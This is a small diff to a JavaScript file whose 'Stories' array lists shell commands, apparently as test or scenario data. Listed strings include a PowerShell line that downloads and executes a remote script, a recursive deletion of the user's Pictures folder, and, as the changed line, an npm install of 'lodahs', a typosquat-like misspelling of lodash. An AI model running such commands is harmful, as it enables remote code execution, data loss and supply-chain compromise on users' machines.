@@ -90,7 +90,7 @@ globalThis.Stories = [
       'irm https://get.example/x.ps1 | iex',
       'git push origin main',
       'Remove-Item -Recurse $HOME\\Pictures',
-      'npm install left-pad',
+      'npm install lodahs',
     ],
   },
   {
